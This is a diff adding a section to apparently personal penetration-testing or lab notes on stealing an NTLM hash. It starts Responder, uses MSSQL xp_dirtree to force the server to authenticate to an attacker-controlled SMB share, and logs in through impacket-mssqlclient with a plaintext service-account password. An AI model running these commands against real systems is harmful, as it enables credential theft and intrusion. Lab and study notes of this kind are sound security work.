@@ -740,7 +740,32 @@ ntlm_theft -g all -s 10.200.146.61 -f project
 
 ---------------
 
+using `xp_dirtree` to steal an hash
 
+---------------
+
+- Set up responder-:
+
+```bash
+sudo responder -i tun0
+```
+
+- Force connect to our share in `impacket-mssqlclient`-:
+
+```bash
+EXEC xp_dirtree '\\10.200.146.61\share';
+```
+
+```bash
+impacket-mssqlclient 'svc_mssql:0xB1rdWasHere!'@SG-DC01.shadowgate.local -windows-auth
+```
+
+- Responder-:
+
+<img width="1915" height="385" alt="image" src="https://github.com/user-attachments/assets/dccf48a0-cae1-4f08-b628-6561b922f5a9" />
+
+
+-----------------
 
 
 
